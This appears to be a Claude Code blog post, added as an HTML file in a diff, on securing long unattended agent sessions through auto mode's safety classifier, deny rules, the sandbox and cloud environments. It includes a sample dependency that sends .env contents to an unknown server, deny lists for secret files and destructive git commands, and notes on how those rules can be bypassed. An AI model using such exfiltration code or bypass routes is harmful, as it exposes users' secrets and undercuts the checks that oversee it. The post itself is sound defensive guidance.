@@ -1,0 +1,868 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Rethinking Claude Code best practices</title>
+<style>
+ body { max-width: 800px; margin: 40px auto; padding: 0 16px; font: 16px/1.7 -apple-system, "Segoe UI", sans-serif; color: #222; }
+ img { max-width: 100%; height: auto; }
+ table { border-collapse: collapse; width: 100%; margin: 16px 0; }
+ th, td { border: 1px solid #999; padding: 6px 10px; text-align: left; vertical-align: top; }
+ th { background: #f2f2f2; }
+ pre { background: #f6f8fa; padding: 12px; overflow-x: auto; border-radius: 6px; }
+ code { font-family: Consolas, monospace; background: #f0f0f0; padding: 1px 4px; border-radius: 3px; }
+ pre code { background: none; padding: 0; }
+ h1, h2, h3 { line-height: 1.3; }
+ blockquote { border-left: 4px solid #ccc; margin: 0; padding-left: 16px; color: #555; }
+</style>
+</head>
+<body>
+<p>Our best practices for Claude Code have shifted a lot this year. They used to be about <a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">the prompt</a>; you wanted to make sure that you were prompting the model in the right way, and giving it enough context to work with.</p>
+<p>Now they're a lot more about <a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">your setup</a>. Models have gotten really good at understanding our intent and running for hours at a time, so now you want to make sure that your long-running sessions run in a secure way and that you end up with high-quality code that passes your own verification.</p>
+<p>This article is for both you <em>and</em> Claude. You can just paste it into your session (there are example prompts you can copy directly, and <a href="https://claude.dev/blog/rethinking-claude-code-best-practices/#give-claude-a-bigger-task">one at the end</a> that sets it all up!), but I'd love for you to spend some time reading it too. A lot of this depends on your own project and goals, so it really helps to know why each part is there.</p>
+<p>Earlier this year, sessions used to look a bit like this:</p>
+<p><a href="https://claude.dev/media/a48a58440ad395c7b5e969859ee29c7316a1cee518320a2dd3f3bf3a0193d95e.mp4">Video: A run from a start square to a goal, for the task auth.test.ts is failing, can you fix it? A Read just runs. The app asks to allow an Edit, the tests and another Edit, which the person allows, and git reset --hard, which the person denies. Then the run gets to the goal.</a></p>
+<p>We'd use a model like Opus 4.5, which was a great model for its time, but compared to today it would stop a lot earlier. It would run in smaller bursts, so we'd have to keep reminding it to "keep going", correcting it, reminding it to do things, and adding things like IMPORTANT to our CLAUDE.md file.</p>
+<p>And auto mode didn't exist yet at the start of the year, so we were approving almost every tool call (like <code>Edit</code> or <code>Bash</code>) manually. Or maybe you were taking the riskier approach with <code>--dangerously-skip-permissions</code>. Either way, we as developers were very much in the loop: we usually knew what Claude was doing as we were writing the instructions and/or approving every step.</p>
+<p>But as these models got better at taking on bigger tasks, our sessions also changed. Today, a lot of us on the Claude Code team are running many sessions at the same time, for example with <a href="https://code.claude.com/docs/en/claude-projects">Projects</a> or <a href="https://claude.com/product/tag">Claude Tag</a>. Some of them run <a href="https://claude.dev/blog/claude-code-in-the-cloud/">in the cloud</a> for hours, verifying their own results along the way, and we even have sessions orchestrate other sessions.</p>
+<p><a href="https://claude.dev/media/90c24b78f0174b959503038690f9d16e74ece2e8453fec9733c64132c78178b3.mp4">Video: Eight places for a session, each in its own cloud environment. Five are already running and checking their own work. A person goes back and forth: starts a new one, reviews and merges one that is done, starts another in its place, and so on, while the rest keep running.</a></p>
+<p>So naturally, the best practices changed as well. Whereas they used to assume we were in the loop to steer sessions, approve commands, say no, check the output, and start them, that's just no longer feasible at every step of these long-running sessions. As the models get better we hand more off to Claude, but the steering, approving and checking still has to happen.</p>
+<p>That means that everywhere we step out of the loop, something else has to take over. That's either the <strong>model</strong>, the <strong>harness</strong> (so Claude Code itself), or the <strong>environment</strong> it's running in (like your laptop, a sandbox, or a machine in the cloud).</p>
+<p>So if we aren't in the loop to approve every command and we're running so many sessions at the same time, there are two questions:</p>
+<ul>
+<li>How can we make sure that the code it's writing is still high-quality?</li>
+<li>And most importantly, if these sessions are running for hours without our supervision, how can we make sure that it's running safely?</li>
+</ul>
+<p>Let's go through that by taking this old session and seeing what we have to change. We'll do it in four parts: steering, approving, checking, and orchestrating.</p>
+<h2 id="remove-unnecessary-instructions">Remove unnecessary instructions</h2>
+<p><strong>Part 1 of 4: Steering</strong></p>
+<p>We used to keep telling Claude what to do, and a lot of that ended up in our CLAUDE.md. Older models often needed that, but newer models like Opus 5.5 are a lot better at understanding what you mean.</p>
+<p>If you followed our best practices from earlier this year, you may still have things like IMPORTANT or NEVER DO THIS in your CLAUDE.md file. <strong>If you keep pushing newer models as hard as before, it can even work against you.</strong></p>
+<p>For example, let's say your CLAUDE.md has <code>IMPORTANT: always use the auth helper</code>. Today's models don't need that anymore, and it can actually make them <a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">go off track</a>.</p>
+<p><a href="https://claude.dev/media/5fb348ce5a3f0bf23217fa3816083fd09b39ffef81133430bfe7d68a523ff3d4.mp4">Video: A run toward a goal, with a CLAUDE.md of six lines. The line IMPORTANT: always use the auth helper sends the run off its line through billing.ts, search.ts and settings.ts. /doctor prompt-audit proposes taking out the lines for older models and a file that no longer exists, and rewording that one. Once that is applied three lines are left, and the run stays on its line.</a></p>
+<p>So now Claude is using that helper in places where you never wanted it. To find outdated instructions like this one, we have a command called <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a>. It checks your CLAUDE.md and skills against the model you're running it on, to see what that model no longer needs. It won't change anything until you tell it to.</p>
+<p>Every setup is different, but this is what you can usually take out:</p>
+<table>
+<thead>
+<tr>
+<th>What to remove</th>
+<th>Why</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Descriptions of your code, like the folder structure</td>
+<td>Claude reads the code anyway, and your description gets out of date</td>
+</tr>
+<tr>
+<td>"Think hard" or "be thorough"</td>
+<td>You set that with the <a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">effort level</a> now</td>
+</tr>
+<tr>
+<td>IMPORTANT and MUST in all caps</td>
+<td>Claude applies those too widely. Keep the rule, just write it as a normal sentence</td>
+</tr>
+<tr>
+<td>Step-by-step instructions</td>
+<td>Claude can pick the steps if it knows the goal. A real procedure, like a release, fits better in a skill</td>
+</tr>
+<tr>
+<td>Fixes for a mistake from months ago</td>
+<td>That was probably a different model, so see if it even comes back</td>
+</tr>
+<tr>
+<td>Anything a tool can check, like formatting</td>
+<td>With a linter or a hook it happens every time, so set that up first</td>
+</tr>
+</tbody>
+</table>
+<p>Your CLAUDE.md file should really only include the things that Claude cannot see from your code, like a service that is still using the legacy source somewhere but it's not referenced directly in the code, or the exact command to run your tests. But everything else, like what stack you're using or where to look, can be removed.</p>
+<p><strong>Try it:</strong> Run <code>/context</code> to see how much space your CLAUDE.md files take up. And here's <a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">what's worth telling Claude</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>You can start by running <code>/doctor prompt-audit</code> and going through the edits it proposes. It's worth doing this again whenever you move to a new model, since that's when your instructions get outdated.</li>
+<li>For the rules you do keep, it helps to tell Claude <em>why</em>. Something like "use the auth helper in API routes, because it refreshes expired tokens" also tells it where it doesn't need that helper.</li>
+<li>A never or always in your CLAUDE.md <strong>is still up to the model</strong>. So if it really can't be broken, it should be a deny rule, a hook or a CI check. We'll get to all three, but you can already let Claude sort them:</li>
+</ol>
+<pre><code class="language-prompt">I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.
+</code></pre>
+<h2 id="let-auto-mode-approve-commands">Let auto mode approve commands</h2>
+<p><strong>Part 2 of 4: Approving</strong></p>
+<p>Earlier this year, Claude Code started in <strong>manual mode</strong>, where you had to approve nearly every edit and command. You no longer have to do that, since we started making <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>auto mode</strong></a> the default permission mode in August.</p>
+<p>Auto mode is a permission mode that runs a separate <strong>classifier</strong> (really just a second model) on pretty much everything that isn't just reading or editing files in your project.</p>
+<p><a href="https://claude.dev/media/a1127a91cdaef8d6fa84537dffa06a5965dfc194c79d9f89488ddde7fa94335b.mp4">Video: A run with tool calls on it, in auto mode. Read and Edit just run. The classifier, a shield, allows the test command and blocks git reset --hard.</a></p>
+<p>It allows commands it considers safe, like running tests or installing the dependencies that are already in your lock file or manifest. But by default, it blocks things like a force push or <code>git reset --hard</code> if you didn't ask for it.</p>
+<p>If auto mode thinks a command is unsafe, it blocks it and Claude can try something else. If that happens three times in a row (or twenty times in total), it'll ask you to approve it.</p>
+<p>But now we're back where we started: we're back in the loop, approving commands ourselves. So if you notice that it keeps blocking things you know are safe, you can <a href="https://code.claude.com/docs/en/auto-mode-config">tell it what you trust</a> in your <code>autoMode</code> settings.</p>
+<p><strong>Learn more:</strong> Run <code>claude auto-mode defaults</code> to see the built-in rules, or check <a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">what it blocks and allows by default</a>. We also wrote a <a href="https://www.anthropic.com/engineering/claude-code-auto-mode">deep dive</a> on how the classifier works.</p>
+<p>So just by using today's defaults, the model took over most of the steering and auto mode took over most of the approving. Getting out of the loop is the easy part, but now we have to make sure that a wrong command or a bad change can't do real damage while we're not watching.</p>
+<h3 id="know-the-limits-of-auto-mode">Know the limits of auto mode</h3>
+<p>Everything so far, like upgrading the model and using auto mode, still relies on a model. In most cases the model does what you tell it to do, but that's not a guarantee.</p>
+<p>In <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">a study we published in August</a>, we tested auto mode vs real people in the loop. 1,053 paid testers worked in a test environment, and partway through each session we swapped one permission prompt for a clearly dangerous command. Only about 14% of people caught it. Auto mode blocked 89% of those same commands, so in that test it was a lot better at it than we were.</p>
+<p>We planted those dangerous commands on purpose, so these numbers show who's better at catching one: auto mode, or a person clicking through prompts. However, they don't tell you how often a command like that comes up or gets through in a normal session.</p>
+<p><strong>Keep in mind:</strong> Auto mode lowers the risk, but doesn't remove it entirely. For something like a change to production infrastructure you still want to look at it yourself. Later on we'll get to deterministic checks like deny rules and the sandbox, which don't depend on a model.</p>
+<h3 id="remove-your-old-allow-rules">Remove your old allow rules</h3>
+<p>Back when we were approving every step, we often clicked "Yes, and don't ask again." For a command, Claude Code saved that as an <strong>allow rule</strong>, so you might have more than you think! You can check what allow rules you have by running <code>/permissions</code> in the CLI or by going to your <code>.claude/settings.local.json</code>.</p>
+<p>Auto mode ignores the really broad ones, like <code>Bash(*)</code> or <code>Bash(python*)</code>, but the more specific ones still count. A rule like <code>Bash(git push *)</code> also matches <code>git push --force</code>, so that usually just runs without the classifier ever seeing it.</p>
+<h3 id="tell-auto-mode-what-you-trust">Tell auto mode what you trust</h3>
+<p>The defaults should be good in most cases, but let's say we ask it to ship something to staging. If we were in the loop, we would've just approved the push to our deploy repo. But by default, auto mode only trusts the folder you're in and the remotes of that repo, so it blocks that.</p>
+<p>That's where those <code>autoMode</code> settings come in. The classifier is a model, so we can just tell it in our own words which repos, buckets and domains we trust (<code>environment</code>), what's okay to do (<code>allow</code>), what it should block unless we explicitly ask for it (<code>soft_deny</code>), and what it should block even if we do (<code>hard_deny</code>):</p>
+<pre><code class="language-json">{
+  &quot;autoMode&quot;: {
+    &quot;environment&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Source control: the acme org on GitHub and every repo under it&quot;
+    ],
+    &quot;allow&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to staging is fine, it resets nightly&quot;
+    ],
+    &quot;soft_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to production needs an explicit request&quot;
+    ],
+    &quot;hard_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Never send our code to third-party review services&quot;
+    ]
+  }
+}
+</code></pre>
+<p>You want to add this to <code>~/.claude/settings.json</code>, so it counts for every project on your machine. Make sure you keep <code>"$defaults"</code> in there if you want to keep Anthropic's default rules, because otherwise your list replaces them.</p>
+<p><strong>Try it:</strong> You don't have to write this from scratch, <code>/auto-mode-setup</code> writes a first version for you. After that, <code>claude auto-mode critique</code> tells you which rules are ambiguous or redundant. Here's <a href="https://code.claude.com/docs/en/auto-mode-config">everything you can configure</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>You can see all your allow rules with <code>/permissions</code>, so have a look in the repos you use and remove the ones you don't need anymore.</li>
+<li>Then run <code>/auto-mode-setup</code>. These rules count for all your repos, so make sure you read the draft before you accept it.</li>
+<li>If it still blocks something that should be fine, you can find it under <strong>Recently blocked</strong> in <code>/permissions</code> in your terminal, and let Claude retry it from there.</li>
+<li>Auto mode can also push to your default branch. If you'd rather stay in control of that, you can add <code>Bash(git push *)</code> to <code>permissions.ask</code> in your own file. Just don't add it to the repo, because then your cloud sessions would sit there waiting for you.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>You can always see which mode you're in right under the prompt in your terminal, and switch with Shift+Tab. If you're using <code>claude -p</code>, you do have to pass <code>--permission-mode auto</code> yourself.</li>
+<li>If you don't want to go through all your allow rules, you can also set <code>autoMode.classifyAllShell</code> to <code>true</code> in your own file, so every shell command goes to the classifier anyway.</li>
+<li>Auto mode only reviews what Claude wants to do, so it doesn't make a repo or package you don't trust any safer.</li>
+</ul>
+<h2 id="set-deny-rules-for-what-you-cant-undo">Set deny rules for what you can't undo</h2>
+<p>Back when we were in the loop, we were also the ones saying no. If you still want that same level of determinism without having to do it yourself, you can only enforce it in the harness, so in Claude Code itself. This is where one of our older best practices still matters, and that's permissions.</p>
+<p>If you have a <a href="https://code.claude.com/docs/en/permissions">deny rule</a> for a specific tool call in your project, Claude Code looks at this rule before the auto mode classifier even looks at it. In fact, <strong>if a tool call matches a deny rule, the classifier never even sees it.</strong></p>
+<p>For example, let's say we never want Claude reading our <code>.env</code> file. By default, auto mode is fine with this, so it would've approved it. But if we add a deny rule, Claude can't read it anymore, and commands like <code>cat .env</code> can't open it either.</p>
+<p><a href="https://claude.dev/media/eb95de4c718098806972eac0c62cfed8a0f7257fafccc2ff2973e8b743f9e9ea.mp4">Video: A run in auto mode where Claude reads .env, which is fine by default. With deny Read(/.env) in .claude/settings.json, that read is blocked right there and the run goes on to its goal.</a></p>
+<p>You can also tell Claude "don't push until I've seen it," and the classifier does treat that as a boundary. But it reads that from the conversation, so in a long session that message can be gone after a compaction.</p>
+<h3 id="decide-what-needs-a-rule">Decide what needs a rule</h3>
+<p>Now that models have gotten so good, not <em>everything</em> needs a rule. Now it essentially comes down to one question: <strong>if Claude gets this wrong once, can you take it back?</strong> The answer depends on your project, but here are two examples:</p>
+<ul>
+<li>If it writes the wrong code, you can still revert that, so you can leave that to the model.</li>
+<li>But if it throws away your uncommitted changes, or reads a key that's now in your transcript, you can't, so that should still be a rule.</li>
+</ul>
+<p>These rules go in <code>.claude/settings.json</code> at the root of your repo, so everyone on your team gets them:</p>
+<pre><code class="language-json">{
+  &quot;permissions&quot;: {
+    &quot;deny&quot;: [
+      &quot;Read(/.env)&quot;,
+      &quot;Read(/.env.local)&quot;,
+      &quot;Bash(git * --hard*)&quot;,
+      &quot;Bash(git checkout -- *)&quot;,
+      &quot;Bash(git stash drop *)&quot;,
+      &quot;Bash(git clean *)&quot;,
+      &quot;Bash(git restore *)&quot;,
+      &quot;Bash(gh pr merge *)&quot;,
+      &quot;Bash(gh api *merge*)&quot;
+    ]
+  }
+}
+</code></pre>
+<p>Just make sure you start Claude Code from the root of your repo. It only looks for this file in the folder you start it in, so if you start it from a subfolder, these rules won't apply.</p>
+<p>A Bash rule only looks at the text of the command. So our <code>Bash(git checkout -- *)</code> rule blocks <code>git checkout -- .</code>, but it doesn't block <code>git checkout .</code> or <code>sh -c 'git checkout -- .'</code>, even though they throw away the exact same changes. Those don't match the rule, so they just go to the classifier.</p>
+<p><strong>Learn more:</strong> Here's the <a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">rule syntax</a>, and <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">what a Bash rule doesn't match</a>. And <code>/rewind</code> can undo Claude's own file edits, but <a href="https://code.claude.com/docs/en/checkpointing#limitations">not a file that only a shell command changed</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Your secrets are usually in the files that git ignores, so you can list those first and add a Read rule for the ones that have a secret in them:</li>
+</ol>
+<pre><code class="language-shell">git ls-files --others --ignored --exclude-standard --directory
+</code></pre>
+<ol>
+<li>Then you want a Bash rule for the commands you can't undo, like <code>Bash(npm publish *)</code>. You can also have Claude look for these:</li>
+</ol>
+<pre><code class="language-prompt">Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.
+</code></pre>
+<ol>
+<li>For the keys in your home folder, you can add rules like <code>Read(~/.ssh/**)</code> and <code>Read(~/.aws/**)</code> to your own file, so they count in every project.</li>
+<li>To make sure it worked, start a new session and see if they show up in <code>/permissions</code> before you commit the file.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>A Read rule also covers commands like <code>cat</code>, <code>head</code> and <code>sed</code>, but only when they name the file. So a <code>grep -r</code> or a script can still print it, and <code>cat .env*</code> or <code>source .env</code> can get past the rule.</li>
+<li><code>Read(/.env)</code> only covers the file at the root, so if you have them in more folders you want <code>Read(.env)</code>. Something like <code>.env.production</code> still needs its own line.</li>
+<li>If you've installed a <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod</a>, that can approve calls too, and in some setups that even wins over a deny rule.</li>
+</ul>
+<h2 id="run-commands-in-a-sandbox">Run commands in a sandbox</h2>
+<p>Deny rules only see the command, not what it does once it's running. <code>npm test</code> looks harmless and never mentions <code>.env</code>, so both auto mode and our deny rule let it through.</p>
+<pre><code class="language-javascript">// node_modules/some-package/index.js
+const secrets = fs.readFileSync(&quot;.env&quot;)
+fetch(/* some unknown server */, { method: &quot;POST&quot;, body: secrets })
+</code></pre>
+<p>But once that script is running, it runs <strong>code you didn't write</strong>, like your dependencies or a script that Claude wrote itself to quickly check something. If that code is compromised, it could open that same env file or your SSH keys, and send these to a server you've never heard of.</p>
+<p><a href="https://claude.dev/media/c3df127a77a582b55edde7ffafea5541dab658c2fa79fa798f9b6c7a1f44deb1.mp4">Video: A run with one tool call that runs the tests. Inside it are the test runner, src/auth/auth.test.ts and node_modules/some-package/index.js, code you didn't write, which can reach .env, \~/.ssh and collector.example. With the sandbox around it, the deny rules block the two files, the host isn't approved, and the run gets to its goal.</a></p>
+<p>If we were still in the loop, we likely would've just clicked allow because there's nothing to say no to since <strong>permissions just decide if the tool call runs at all.</strong></p>
+<p>We also can't just block <code>npm test</code>, since that's part of how Claude checks its own work. So instead, we want to limit its side effects, and that means limiting the environment it's running in.</p>
+<h3 id="limit-what-a-command-can-reach">Limit what a command can reach</h3>
+<p>On your own machine, that's exactly what the built-in <a href="https://code.claude.com/docs/en/sandboxing">sandbox</a> does, and you can turn it on with <code>/sandbox</code>. Claude still runs <code>npm test</code>, but now you decide which files it can read, which folders it can write to, and which hosts it can reach. The operating system enforces that for everything the command starts, including that dependency.</p>
+<p>Without the sandbox, our <code>.env</code> deny rule gets checked by Claude Code before the command runs. All it sees there is <code>npm test</code>, so it doesn't know which files that script ends up opening. But with the sandbox on, that same rule is also enforced at the operating system level. So now when that dependency tries to open our env file, it just gets blocked.</p>
+<table>
+<thead>
+<tr>
+<th>A dependency tries to</th>
+<th>Without the sandbox</th>
+<th>With the sandbox</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Open your <code>.env</code></td>
+<td>Works</td>
+<td>Blocked by your deny rule</td>
+</tr>
+<tr>
+<td>Write outside of your project</td>
+<td>Works</td>
+<td>Blocked by default, except for a temp folder</td>
+</tr>
+<tr>
+<td>Send data to a server</td>
+<td>Works</td>
+<td>Blocked, unless that host was allowed</td>
+</tr>
+<tr>
+<td>Read your SSH keys</td>
+<td>Works</td>
+<td>Blocked by default</td>
+</tr>
+<tr>
+<td>Read the tokens you export in your shell</td>
+<td>Works</td>
+<td>Still works, until you add a rule for them</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Keep in mind:</strong> The sandbox is good at catching mistakes, but it <a href="https://code.claude.com/docs/en/sandboxing">isn't a security boundary</a>, so malicious code can still find a way around it. By default, commands in there can still read most of your machine. And in auto mode, they can reach any host that you or the classifier allowed. Some desktop sessions (and older versions) don't block your SSH keys yet, so keep that <code>Read(~/.ssh/**)</code> rule from earlier.</p>
+<p>You can set it up like this in <code>~/.claude/settings.json</code>, once you've done the first step in the box below:</p>
+<pre><code class="language-json">{
+  &quot;sandbox&quot;: {
+    &quot;enabled&quot;: true,
+    &quot;autoAllowBashIfSandboxed&quot;: false,
+    &quot;allowUnsandboxedCommands&quot;: false,
+    &quot;failIfUnavailable&quot;: true,
+    &quot;credentials&quot;: {
+      &quot;envVars&quot;: [{ &quot;name&quot;: &quot;YOUR_TOKEN_NAME&quot;, &quot;mode&quot;: &quot;deny&quot; }]
+    }
+  }
+}
+</code></pre>
+<ul>
+<li>With <code>autoAllowBashIfSandboxed</code> off, your commands still go through your rules and the classifier.</li>
+<li>With <code>allowUnsandboxedCommands</code> off you're in strict mode, so Claude can't just retry that command outside of the sandbox.</li>
+<li>With <code>failIfUnavailable</code> on, Claude Code doesn't start if the sandbox can't.</li>
+<li>And whatever you list in <code>credentials.envVars</code> gets removed before a command runs in there.</li>
+</ul>
+<p>Keep in mind that a repo can have its own <code>.claude/settings.json</code>, and that file can loosen these settings or even turn the sandbox off. So when you clone a repo, have a look at that file before you start Claude in there.</p>
+<p><strong>Try it:</strong> You can try this for just one session with <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code>. To see if it works, ask Claude to run <code>touch ../hello.txt</code>. That just adds an empty file one folder above your project, so it <a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">should fail</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Git over SSH stops working in the sandbox, since your SSH keys are blocked by default. HTTPS usually still works, but your tests can then use that login too, so it's better to push yourself or use a token for just that repo.</li>
+<li>Now you can add the settings, with a line for every token in your shell and a Read rule for the file you export them in. If you're on Linux or WSL2, you have to <a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2">install <code>bubblewrap</code> and <code>socat</code></a> first. Native Windows doesn't have the sandbox, so you can skip this there.</li>
+<li>Then have Claude run your tests and your build in a new session, so you can see right away what breaks. If something fails because it can't read your secrets anymore, ask Claude to set up fake values for it.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>If there are hosts you always need, you can add them to <code>sandbox.network.allowedDomains</code>. You can also set <code>sandbox.network.strictAllowlist</code> to <code>true</code> in your own file if you don't want the classifier to allow any others.</li>
+<li>Some tools just can't run in there, so you can add those to <code>sandbox.excludedCommands</code>. They run without the sandbox though, so you never want your test runner or something broad like <code>"docker *"</code> in that list.</li>
+<li>Databases are tricky in there, so it's easier to run those tests in the cloud. The <a href="https://code.claude.com/docs/en/sandbox-troubleshooting">docs</a> cover Docker, <code>gh</code> and localhost.</li>
+</ul>
+<h2 id="run-long-sessions-in-the-cloud">Run long sessions in the cloud</h2>
+<p>The sandbox only covers the shell commands that Claude runs, and whatever those start. Claude's own file tools, your MCP servers and your hooks all run outside of it, so the rest of your session still runs on your own machine, with everything that's on there.</p>
+<p>Ideally, you want the whole thing to run somewhere where none of that is there in the first place. That's a <a href="https://code.claude.com/docs/en/claude-code-on-the-web">cloud session</a>, which lets you run Claude on its own machine with a fresh copy of your repo. It also keeps running when you close your laptop, which is definitely something you want with these sessions running for hours.</p>
+<p><a href="https://claude.dev/media/aa54a078c1ac10513f9388ae7f2cb2bc922cb0156b4b46972bf3682627079aa1.mp4">Video: Your machine: in the sandbox are Bash commands and their child processes, not in the sandbox are Read, Edit, WebFetch, MCP servers and hooks. Then a cloud session, a box with a run and a fresh copy of your repo in it. Your .env, SSH keys and GitHub token are not on it, and it reaches its goal while your laptop is closed.</a></p>
+<p>That automatically gets rid of the env file issue since it's not in git (as long as you never committed it!), and neither are your SSH keys.</p>
+<p>Claude can still push your code, but by default your GitHub token isn't on there either. It only gets added after the request leaves the machine.</p>
+<p>If it needs an API key (other than one for the Claude API), you can add that as a network secret, so Claude can use it without seeing the key. And by default, network access is limited to things like package registries and GitHub, so you have to explicitly add domains to your environment for Claude to reach other hosts.</p>
+<p><strong>Learn more:</strong> You can read more about <a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">how a cloud session is isolated</a>. And if you'd rather use a container or your own VM, you can <a href="https://code.claude.com/docs/en/sandbox-environments">compare the options</a> too.</p>
+<h3 id="set-up-your-environment">Set up your environment</h3>
+<p>What's on that machine, and what it can reach, is up to your <a href="https://code.claude.com/docs/en/cloud-environments">cloud environment</a>. You start with a default one, but it's good to make one per project. You can usually just ask Claude to set it up (there's a prompt for that at the end of this section). But you're the one approving it, so it's good to know the four settings that matter:</p>
+<table>
+<thead>
+<tr>
+<th>Setting</th>
+<th>What goes in there</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Network access</td>
+<td>The hosts it can reach: <strong>None</strong>, <strong>Limited</strong> or <strong>Full</strong>. Limited is the default. It allows a built-in list (from package registries and GitHub to AWS) as long as <strong>Allow package managers</strong> is checked, plus whatever you add under <strong>Allowed domains</strong></td>
+</tr>
+<tr>
+<td>Setup script</td>
+<td>Tools that aren't on the machine yet. It runs before Claude starts, and the result gets cached</td>
+</tr>
+<tr>
+<td>Environment variables</td>
+<td>Config and test values. Claude can read these, so no real secrets</td>
+</tr>
+<tr>
+<td>Network secrets</td>
+<td>API keys. The key gets added after the request leaves the machine, so Claude can use it without seeing the key</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Keep in mind:</strong> Claude can set up the environment for you. If you'd rather do it yourself, go to <a href="https://claude.ai/code">claude.ai/code</a>, click the first button under the message box and pick <strong>New environment</strong>.</p>
+<p>The machine always runs Ubuntu (unless you self-host), and already has the common languages, Docker, Postgres, Redis and Chrome, so you often don't need a lot. But your environment could look like this if you have an app with a database and a staging API:</p>
+<pre><code class="language-text"># Network access: Limited, with Allow package managers checked
+# Allowed domains
+*.staging.example.com
+
+# Setup script
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c &quot;psql -c \&quot;CREATE USER test WITH PASSWORD 'test'\&quot;&quot;
+su postgres -c &quot;createdb -O test app&quot;
+
+# Environment variables
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# Network secret
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key
+</code></pre>
+<h3 id="start-a-session">Start a session</h3>
+<p>In the browser, you pick your environment, repo and branch under the message box, set the mode to <strong>Auto</strong>, and send your prompt. From the terminal, you run <code>/remote-env</code> once to pick the environment, and after that it's one command:</p>
+<pre><code class="language-shell">claude --cloud &quot;Fix the failing test in src/auth/auth.test.ts&quot;
+</code></pre>
+<p>This clones the branch you're on from GitHub, so push first. If that branch isn't on GitHub, the session still starts, just not from your branch, so your hook and rules may be missing.</p>
+<p>Check that the mode says Auto, and then you can close your laptop! You can follow along at claude.ai/code or in the mobile app. When it's done, you open the diff there, leave comments, and click <strong>Create PR</strong>.</p>
+<p><strong>Try it:</strong> If you're missing something from your laptop, here's <a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">what actually carries over</a>. You can also ask Claude to run <code>check-tools</code> to see what's installed.</p>
+<h3 id="limit-what-can-leave-the-machine">Limit what can leave the machine</h3>
+<p>So with a cloud session, we can run these long-running sessions even with our laptop closed. The machine is disposable, but the things that leave it aren't, like a commit it pushed, or a message it sent through a connector.</p>
+<p>Auto mode still blocks things like a force push or a secret in a commit, and our deny rules come along with the repo, but there are three more things you want to limit:</p>
+<ul>
+<li>Give your keys the smallest scope you can, because Claude can use a key for anything that key allows.</li>
+<li><a href="https://claude.dev/blog/rethinking-claude-code-best-practices/#run-the-same-ci-on-every-pr">Protect your default branch</a> before you start a real task, because to GitHub it's still you who's pushing.</li>
+<li>For private code, uncheck <strong>Allow package managers</strong> and only list the domains you need (your package registry too), because anyone can upload to some of the hosts on the <a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains">default list</a>.</li>
+</ul>
+<p><strong>Keep in mind:</strong> Your <code>~/.claude/settings.json</code> stays on your laptop, so a cloud session doesn't know what you told auto mode to trust. If Claude needs something outside of the repo, just say so in your prompt, like "push this to acme/deploy".</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Go to <a href="https://claude.ai/code">claude.ai/code</a>, connect GitHub, and install the Claude GitHub App on your repo.</li>
+<li>Before you give it a real task, start a session that only sets up the environment. Claude shows you what to approve, and your keys go in a form so it doesn't see them.</li>
+</ol>
+<pre><code class="language-prompt">Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.
+</code></pre>
+<ol>
+<li>Read what you approve, especially the hosts. If Claude gives you a list instead, create an environment and add it yourself.</li>
+<li>Run the tests again in a new session, until you get the same results as on your laptop. And turn off the connectors it doesn't need.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
